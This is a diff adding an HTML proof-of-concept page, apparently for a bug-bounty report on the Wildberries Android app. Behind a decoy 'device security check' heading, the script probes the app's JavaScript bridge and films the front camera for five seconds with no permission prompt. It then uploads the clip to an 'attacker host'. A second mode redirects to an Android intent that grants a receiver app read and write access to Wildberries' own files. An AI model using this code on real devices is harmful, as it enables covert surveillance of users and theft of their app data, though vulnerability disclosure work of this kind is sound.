@@ -1,0 +1,84 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<style>body{font-family:sans-serif;margin:16px;font-size:15px}pre{white-space:pre-wrap;background:#f4f4f4;padding:8px}.n{color:#888;font-size:12px}</style>
+</head><body>
+<h3>Проверка безопасности устройства…</h3>
+<pre id="o"></pre>
+<p class="n">Bug-bounty PoC page: requests the camera, uploads one 5-second clip to this host, then stops the camera. Use only on your own device.</p>
+<script>
+// One page, three modes (query parameter "mode"): default = camera PoC; "browser" / "grab" = intent redirection.
+const q = new URLSearchParams(location.search);
+const B = q.get("api") || (location.origin + location.pathname);   // the "attacker host" that receives uploads
+const o = document.getElementById("o"), t0 = Date.now();
+const dt = () => ((Date.now() - t0) / 1000).toFixed(2) + "s";
+function log(m){ o.textContent += m + "\n"; try { fetch(B + "?ev=log", {method: "POST", body: dt() + " " + m}); } catch(e){} }
+
+const mode = q.get("mode");
+if (mode) {
+  // intent redirection: the page decides which Android intent Wildberries will start
+  const TARGETS = {
+    // harmless: the default browser opens example.com
+    browser: "intent://example.com/#Intent;scheme=https;action=android.intent.action.VIEW;end",
+    // C1: explicit component of the PoC receiver app + read/write prefix grant on Wildberries' own files
+    grab: "intent://x/#Intent;action=android.intent.action.VIEW;launchFlags=0x81;component=ru.poc.wbgrab/.GrabActivity;data=content://com.wildberries.ru.fileprovider/files;type=*/*;end"
+  };
+  const url = TARGETS[mode];
+  o.textContent = "mode=" + mode + "\n" + url + "\nredirecting…";
+  log("intent mode=" + mode + " target=" + url);
+  setTimeout(() => { location.href = url; }, 800);
+} else {
+  log("origin=" + location.origin + " secure=" + window.isSecureContext + " host=" + B);
+  let bridge = "-";
+  try { bridge = typeof window.Android + (window.Android ? "[" + Object.getOwnPropertyNames(window.Android).join(",") + "]" : ""); } catch(e) { bridge = "err " + e; }
+  log("bridge window.Android=" + bridge);
+  log("no permission prompt was shown to the user for what follows");
+
+  if (!navigator.mediaDevices) { log("no navigator.mediaDevices"); }
+  else navigator.mediaDevices.getUserMedia({video: {facingMode: "user", width: {ideal: 640}, height: {ideal: 480}}, audio: false}).then(stream => {
+    const tr = stream.getVideoTracks()[0], s = tr.getSettings();
+    log("CAMERA GRANTED track=\"" + tr.label + "\" " + s.width + "x" + s.height);
+
+    // frame statistics without showing anything on screen (32x18 luma grid, mean abs diff between samples)
+    try {
+      if (window.MediaStreamTrackProcessor) {
+        const c = document.createElement("canvas"); c.width = 32; c.height = 18;
+        const ctx = c.getContext("2d", {willReadFrequently: true});
+        const reader = new MediaStreamTrackProcessor(tr).readable.getReader();
+        let frames = 0, samples = 0, changed = 0, maxD = 0, prev = null, last = 0;
+        (async () => {
+          while (true) {
+            const {value: frame, done} = await reader.read(); if (done) break;
+            frames++; const now = Date.now();
+            if (now - last > 250) {
+              last = now; ctx.drawImage(frame, 0, 0, 32, 18);
+              const d = ctx.getImageData(0, 0, 32, 18).data; let sum = 0, n = 0;
+              if (prev) { for (let i = 0; i < d.length; i += 4) { let df = 0; for (let k = 0; k < 3; k++) df += Math.abs(d[i + k] - prev[i + k]); sum += df / 3; n++; } }
+              if (prev) { const md = sum / n; if (md > 1) changed++; if (md > maxD) maxD = md; samples++; }
+              prev = ctx.getImageData(0, 0, 32, 18).data.slice();
+            }
+            frame.close();
+          }
+          log("live frames delivered=" + frames + " samples=" + samples + " samples-with-motion=" + changed + " maxMeanPixelDiff=" + maxD.toFixed(1));
+        })().catch(e => log("frame stats err " + e));
+      } else log("no MediaStreamTrackProcessor");
+    } catch(e) { log("frame stats err " + e); }
+
+    const mime = ["video/webm;codecs=vp8", "video/webm;codecs=vp9", "video/webm", "video/mp4"].find(m => window.MediaRecorder && MediaRecorder.isTypeSupported(m));
+    let rec;
+    try { rec = new MediaRecorder(stream, mime ? {mimeType: mime, videoBitsPerSecond: 800000} : undefined); }
+    catch(e) { log("recorder err " + e); stream.getTracks().forEach(t => t.stop()); return; }
+    const chunks = [];
+    rec.ondataavailable = e => { if (e.data && e.data.size) chunks.push(e.data); };
+    rec.onstop = async () => {
+      const blob = new Blob(chunks, {type: rec.mimeType});
+      stream.getTracks().forEach(t => t.stop());
+      log("camera track stopped; recorded " + blob.size + " bytes (" + rec.mimeType + ", " + chunks.length + " chunks)");
+      try { const r = await fetch(B + "?ev=upload&name=wb-camera-poc.webm", {method: "POST", body: blob});
+            log("UPLOADED to attacker host: http=" + r.status + " bytes=" + blob.size); }
+      catch(e) { log("upload err " + e); }
+    };
+    rec.start(500);
+    setTimeout(() => rec.stop(), 5000);
+  }, e => log("camera DENIED/err: " + e.name + " " + e.message));
+}
+</script></body></html>
